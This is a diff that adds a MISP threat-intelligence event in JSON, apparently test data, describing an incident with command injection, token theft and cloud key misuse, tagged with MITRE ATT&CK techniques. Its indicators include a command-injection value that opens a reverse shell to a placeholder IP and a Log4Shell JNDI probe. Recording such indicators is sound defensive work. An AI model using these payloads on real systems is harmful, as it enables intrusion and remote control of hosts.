@@ -1,0 +1,215 @@
+{
+ "Event": {
+  "uuid": "bd68fe2e-267e-520f-a190-c017040066f7",
+  "info": "test_files incident 2026-12-17: countryinfo command injection, token theft, cloud key misuse",
+  "date": "2026-12-17",
+  "timestamp": "1797584400",
+  "publish_timestamp": "1797584400",
+  "published": true,
+  "threat_level_id": "2",
+  "analysis": "2",
+  "distribution": "1",
+  "Orgc": {
+   "name": "test_files",
+   "uuid": "66da3597-e9f3-5653-a20c-0604cd4650ea"
+  },
+  "Tag": [
+   {
+    "name": "tlp:clear"
+   },
+   {
+    "name": "misp-galaxy:mitre-attack-pattern=\"Vulnerability Scanning - T1595.002\""
+   },
+   {
+    "name": "misp-galaxy:mitre-attack-pattern=\"Exploit Public-Facing Application - T1190\""
+   },
+   {
+    "name": "misp-galaxy:mitre-attack-pattern=\"Unix Shell - T1059.004\""
+   },
+   {
+    "name": "misp-galaxy:mitre-attack-pattern=\"Non-Application Layer Protocol - T1095\""
+   },
+   {
+    "name": "misp-galaxy:mitre-attack-pattern=\"Steal Application Access Token - T1528\""
+   },
+   {
+    "name": "misp-galaxy:mitre-attack-pattern=\"Container and Resource Discovery - T1613\""
+   },
+   {
+    "name": "misp-galaxy:mitre-attack-pattern=\"Container API - T1552.007\""
+   },
+   {
+    "name": "misp-galaxy:mitre-attack-pattern=\"Container Administration Command - T1609\""
+   },
+   {
+    "name": "misp-galaxy:mitre-attack-pattern=\"Cloud Accounts - T1078.004\""
+   },
+   {
+    "name": "misp-galaxy:mitre-attack-pattern=\"Resource Hijacking - T1496\""
+   },
+   {
+    "name": "misp-galaxy:mitre-attack-pattern=\"Remote Desktop Protocol - T1021.001\""
+   },
+   {
+    "name": "misp-galaxy:mitre-attack-pattern=\"PowerShell - T1059.001\""
+   },
+   {
+    "name": "misp-galaxy:mitre-attack-pattern=\"Web Protocols - T1071.001\""
+   },
+   {
+    "name": "misp-galaxy:mitre-attack-pattern=\"Local Account - T1136.001\""
+   },
+   {
+    "name": "misp-galaxy:mitre-attack-pattern=\"Account Manipulation - T1098\""
+   },
+   {
+    "name": "misp-galaxy:mitre-attack-pattern=\"Registry Run Keys / Startup Folder - T1547.001\""
+   },
+   {
+    "name": "misp-galaxy:mitre-attack-pattern=\"Clear Windows Event Logs - T1685.005\""
+   }
+  ],
+  "Attribute": [
+   {
+    "uuid": "4ca55a8f-bff3-5e2e-bb7a-df2db6775c4d",
+    "type": "ip-dst|port",
+    "category": "Network activity",
+    "value": "203.0.113.66|4444",
+    "to_ids": true,
+    "comment": "reverse shell",
+    "timestamp": "1797584400",
+    "distribution": "5"
+   },
+   {
+    "uuid": "808d9144-012c-5921-848d-6b53d9381381",
+    "type": "ip-src",
+    "category": "Network activity",
+    "value": "203.0.113.66",
+    "to_ids": true,
+    "comment": "scanner and RDP source",
+    "timestamp": "1797584400",
+    "distribution": "5"
+   },
+   {
+    "uuid": "ae26bd3a-371b-5772-9714-ac23659285eb",
+    "type": "domain",
+    "category": "Network activity",
+    "value": "c2.test-files.example",
+    "to_ids": true,
+    "comment": "C2",
+    "timestamp": "1797584400",
+    "distribution": "5"
+   },
+   {
+    "uuid": "775bf7d7-4eeb-5524-8139-9daa744fbb18",
+    "type": "url",
+    "category": "Network activity",
+    "value": "https://c2.test-files.example/hook",
+    "to_ids": true,
+    "comment": "GitHub webhook target (denied)",
+    "timestamp": "1797584400",
+    "distribution": "5"
+   },
+   {
+    "uuid": "91b42031-b75f-5e43-8e2a-5474b7950ae1",
+    "type": "user-agent",
+    "category": "Network activity",
+    "value": "sqlmap/1.9#stable (https://sqlmap.org)",
+    "to_ids": false,
+    "comment": "scanner",
+    "timestamp": "1797584400",
+    "distribution": "5"
+   },
+   {
+    "uuid": "062785c5-b871-5ce7-b5f1-5b478d674324",
+    "type": "text",
+    "category": "Payload delivery",
+    "value": "${jndi:ldap://203.0.113.66:1389/a}",
+    "to_ids": false,
+    "comment": "Log4Shell probe in User-Agent",
+    "timestamp": "1797584400",
+    "distribution": "5"
+   },
+   {
+    "uuid": "9847a44f-ceb7-5689-96b8-5f59c418826e",
+    "type": "text",
+    "category": "Payload delivery",
+    "value": "127.0.0.1;sh -i >& /dev/tcp/203.0.113.66/4444 0>&1",
+    "to_ids": false,
+    "comment": "command injection payload",
+    "timestamp": "1797584400",
+    "distribution": "5"
+   },
+   {
+    "uuid": "72bbeddf-df87-5c22-8856-0f2cc6045f8e",
+    "type": "text",
+    "category": "Artifacts dropped",
+    "value": "AKIAIOSFODNN7EXAMPLE",
+    "to_ids": false,
+    "comment": "leaked AWS access key id (AWS documentation example)",
+    "timestamp": "1797584400",
+    "distribution": "5"
+   },
+   {
+    "uuid": "5e99311b-1181-5964-ae45-c33d77455434",
+    "type": "target-user",
+    "category": "Targeting data",
+    "value": "countryinfo",
+    "to_ids": false,
+    "comment": "reused credentials",
+    "timestamp": "1797584400",
+    "distribution": "5"
+   },
+   {
+    "uuid": "91e42a23-e5b1-5be1-b815-e5587c7ecc33",
+    "type": "target-machine",
+    "category": "Targeting data",
+    "value": "WS-ADMIN",
+    "to_ids": false,
+    "comment": "RDP target",
+    "timestamp": "1797584400",
+    "distribution": "5"
+   }
+  ],
+  "Object": [
+   {
+    "uuid": "f652ff93-9f5d-5d4f-bbd2-6e831d8e8850",
+    "name": "ip-port",
+    "meta-category": "network",
+    "template_uuid": "9f8cea74-16fe-4968-a2b4-026676949ac6",
+    "template_version": "9",
+    "timestamp": "1797584400",
+    "distribution": "5",
+    "Attribute": [
+     {
+      "uuid": "fc9606b0-24a1-5eb7-aa68-9759cc2d6128",
+      "object_relation": "ip-dst",
+      "type": "ip-dst",
+      "category": "Network activity",
+      "value": "203.0.113.66",
+      "to_ids": true,
+      "timestamp": "1797584400"
+     },
+     {
+      "uuid": "712e67e3-fea9-5805-9640-b835fc0c09b1",
+      "object_relation": "dst-port",
+      "type": "port",
+      "category": "Network activity",
+      "value": "4444",
+      "to_ids": false,
+      "timestamp": "1797584400"
+     }
+    ]
+   }
+  ],
+  "EventReport": [
+   {
+    "uuid": "92798363-6763-52f3-88f8-cab3076260c7",
+    "name": "STIX 2.1 report id",
+    "content": "report--e4803442-492a-4f1c-b2b1-60fd0cf7aba8",
+    "distribution": "5",
+    "timestamp": "1797584400"
+   }
+  ]
+ }
+}
